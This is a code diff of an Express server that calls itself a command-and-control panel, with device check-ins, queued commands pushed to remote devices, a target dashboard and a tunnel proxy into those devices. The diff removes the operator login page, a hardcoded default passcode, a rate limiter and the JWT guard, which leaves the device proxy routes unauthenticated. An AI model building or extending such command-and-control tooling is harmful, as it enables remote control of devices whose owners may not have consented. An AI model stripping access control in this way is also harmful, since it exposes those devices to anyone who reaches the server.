@@ -17,9 +17,6 @@ const app = express();
 const PORT = process.env.PORT || 10000;
 const IS_PROD = process.env.NODE_ENV === 'production';
 
-const DEFAULT_C2_PASSWORD = 'admin1337';
-const C2_PASSWORD = process.env.C2_PASSWORD || DEFAULT_C2_PASSWORD;
-
 // Trust reverse proxy headers on Railway / Render / Fly.io
 app.set('trust proxy', 1);
 
@@ -87,14 +84,6 @@ const tunnelPollLimiter = rateLimit({
   message: { error: 'Tunnel polling rate limit exceeded.' }
 });
 
-const operatorLimiter = rateLimit({
-  windowMs: 15 * 60 * 1000,
-  max: 600,
-  standardHeaders: true,
-  legacyHeaders: false,
-  message: { error: 'Operator request rate limit exceeded.' }
-});
-
 app.use(express.json({ limit: '50mb' }));
 app.use(express.urlencoded({ extended: true, limit: '50mb' }));
 
@@ -111,10 +100,6 @@ app.post('/rotate', (req, res, next) => {
 app.post('/logout', (req, res, next) => {
     req.url = '/logout';
     authRoutes(req, res, next);
-});
-
-app.get('/login', (req, res) => {
-    return serveLoginPage(req, res);
 });
 
 app.get('/logout', (req, res) => {
@@ -327,31 +312,6 @@ function getCookie(cookieHeader, name) {
     return matches ? decodeURIComponent(matches[1]) : null;
 }
 
-// Authentication Check: Verifies valid access token JWT
-function isAuthenticated(req) {
-    const accessToken = req.cookies?.access_token || getCookie(req.headers?.cookie, 'access_token');
-    if (!accessToken) return false;
-    try {
-        const secret = process.env.ACCESS_SECRET || ACCESS_SECRET;
-        jwt.verify(accessToken, secret);
-        return true;
-    } catch (e) {
-        return false;
-    }
-}
-
-// Device Connection Auth Guard Middleware for Protected Proxy Routes
-function requireDeviceConnectAuth(req, res, next) {
-    if (isAuthenticated(req)) {
-        return next();
-    }
-    const isJson = req.headers['accept']?.includes('application/json') || req.path.startsWith('/api/') || req.xhr;
-    if (isJson) {
-        return res.status(401).json({ error: 'Unauthorized: Passcode required to connect to device.' });
-    }
-    return res.redirect('/login');
-}
-
 function dispatchCommand(deviceId, cmd) {
     let waiters = longPollWaiters.get(deviceId) || [];
     while (waiters.length > 0) {
@@ -366,50 +326,6 @@ function dispatchCommand(deviceId, cmd) {
     if (!commandQueues.has(deviceId)) commandQueues.set(deviceId, []);
     commandQueues.get(deviceId).push(cmd);
     return false;
-}
-
-// LOGIN HTML PAGE
-function serveLoginPage(req, res, errorMsg = '') {
-    const html = `<!DOCTYPE html>
-<html lang="en">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
-    <title>LAB-RATS | C2 LOGIN</title>
-    <link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;700;900&display=swap" rel="stylesheet">
-    <style>
-        * { box-sizing: border-box; margin: 0; padding: 0; }
-        body { background-color: #02080d; background-image: radial-gradient(circle at 50% 0%, rgba(0,242,255,.16) 0, rgba(0,168,179,.05) 40%, transparent 80%), radial-gradient(circle at 0% 100%, rgba(0,242,255,.09) 0, transparent 50%), radial-gradient(circle at 100% 100%, rgba(0,242,255,.09) 0, transparent 50%); color: #00f2ff; font-family: 'Orbitron', sans-serif; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; width: 100%; overflow-x: hidden; padding: 15px; }
-        .login-card { background: rgba(15,15,25,0.75); backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px); border: 1px solid #00f2ff; padding: 35px 25px; border-radius: 16px; text-align: center; box-shadow: 0 0 50px rgba(0,242,255,0.2); width: 100%; max-width: 450px; position: relative; overflow: hidden; word-break: break-word; overflow-wrap: break-word; }
-        .title-font { font-family: 'Orbitron', sans-serif !important; font-weight: 900 !important; font-size: clamp(1.1rem, 5vw, 1.6rem) !important; letter-spacing: 2px !important; margin-bottom: 20px; color: #00f2ff; line-height: 1.2; text-transform: uppercase; word-break: break-word; overflow-wrap: break-word; }
-        input[type=password] { background: #000; border: 1px solid rgba(0,242,255,0.4); color: #fff; padding: 14px; margin-bottom: 20px; width: 100%; border-radius: 8px; outline: none; text-align: center; font-family: 'Orbitron', monospace; font-size: 16px; transition: 0.3s; }
-        input[type=password]:focus { border-color: #00f2ff; box-shadow: 0 0 20px rgba(0,242,255,0.3); }
-        button { background: rgba(0,242,255,0.1); border: 1px solid #00f2ff; color: #00f2ff; padding: 14px 28px; width: 100%; border-radius: 8px; font-weight: 900; font-family: 'Orbitron', sans-serif; cursor: pointer; letter-spacing: 2px; text-transform: uppercase; transition: 0.3s; }
-        button:hover { background: #00f2ff; color: #000; box-shadow: 0 0 30px #00f2ff; }
-        .error-msg { color: #ff3131; font-size: 0.75rem; margin-bottom: 15px; font-weight: bold; letter-spacing: 1px; word-break: break-word; }
-        @media (max-width: 480px) {
-            .login-card { padding: 22px 16px !important; max-width: 95vw !important; }
-            .title-font { font-size: 1.15rem !important; letter-spacing: 1px !important; margin-bottom: 14px !important; }
-            input[type=password], button { padding: 12px !important; font-size: 14px !important; }
-        }
-    </style>
-</head>
-<body>
-    <div class="login-card">
-        <img src="/c2/render_c2_header.png?v=${Date.now()}" style="width: 100%; max-width: 360px; height: auto; margin: 0 auto 20px auto; display: block; object-fit: contain;" alt="LAB-RATS">
-        <div class="title-font">DEVICE CONNECT AUTH</div>
-        ${errorMsg ? `<div class="error-msg">${esc(errorMsg)}</div>` : ''}
-        <form action="/login" method="POST">
-            <input type="password" name="password" placeholder="ENTER C2 PASSCODE" required autofocus>
-            <button type="submit">AUTHENTICATE</button>
-        </form>
-    </div>
-    <div class="card" style="text-align: center; color: var(--neon-cyan); font-size: 0.65rem; margin-top: 20px; font-family: 'Orbitron', sans-serif; letter-spacing: 0.5px; line-height: 1.5; padding: 10px; max-width: 450px; width: 100%; word-break: break-word; overflow-wrap: break-word;">
-        &copy;K4N3CO.LABS 2026 // "The ones who MIND don't matter... The ones who MATTER don't mind..." // Push the Limits
-    </div>
-</body>
-</html>`;
-    res.send(html);
 }
 
 // Ingestion Handler for device check-ins
@@ -634,7 +550,7 @@ function handleTunnelResponse(req, res) {
 }
 app.post(['/tunnel-response', '/checkin/tunnel-response'], handleTunnelResponse);
 
-// UNAUTHENTICATED C2 TARGETS DASHBOARD
+// C2 TARGETS DASHBOARD
 app.get(['/terminal/targets', '/proxy/terminal/targets'], (req, res) => {
     let deviceId = req.query.deviceId || getCookie(req.headers?.cookie, 'c2_target_device') || lastActiveDeviceId;
     let dev = deviceId ? devices.get(deviceId) : null;
@@ -1037,8 +953,8 @@ app.get('/', (req, res) => {
     res.send(html);
 });
 
-// Protected Device Tunnel Proxy Routes (Require Passcode / Device Connect Auth)
-app.all('/proxy*', requireDeviceConnectAuth, (req, res) => {
+// Device Tunnel Proxy Routes (Proxies directly to device; device handles its own passcode auth via AuthController/PasswordHasher)
+app.all('/proxy*', (req, res) => {
     if (req.path === '/favicon.ico') return res.status(404).end();
 
     let deviceId = req.query.deviceId;
